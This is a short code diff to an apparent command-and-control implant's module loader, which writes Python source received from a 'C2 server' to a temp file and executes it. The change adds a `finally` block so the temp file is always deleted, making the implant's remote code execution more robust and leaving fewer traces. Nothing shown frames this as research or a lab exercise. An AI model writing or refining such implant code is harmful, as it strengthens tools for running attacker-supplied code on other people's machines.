@@ -65,6 +65,7 @@ class ModuleLoader:
     def execute_from_source(self, source: str, args: list[str] = None) -> str:
         """Execute a module from raw Python source code (sent from server).
         The source must define a `run(args)` function."""
+        temp_path = None
         try:
             with tempfile.NamedTemporaryFile(
                 mode="w", suffix=".py", delete=False, dir=tempfile.gettempdir()
@@ -82,12 +83,18 @@ class ModuleLoader:
             if not hasattr(module, "run"):
                 return "Inline module has no 'run(args)' function"
 
-            result = module.run(args or [])
-            os.unlink(temp_path)
-            return result
+            return module.run(args or [])
 
         except Exception:
             return f"Inline module error:\n{traceback.format_exc()}"
+        finally:
+            # The source can be arbitrary code: unlink even when it raises, or
+            # every failed inline module leaves a file in the temp directory.
+            if temp_path:
+                try:
+                    os.unlink(temp_path)
+                except OSError:
+                    pass
 
     def load_from_server(self, module_name: str, server_callback=None) -> str:
         """Request a module from the C2 server and execute it.
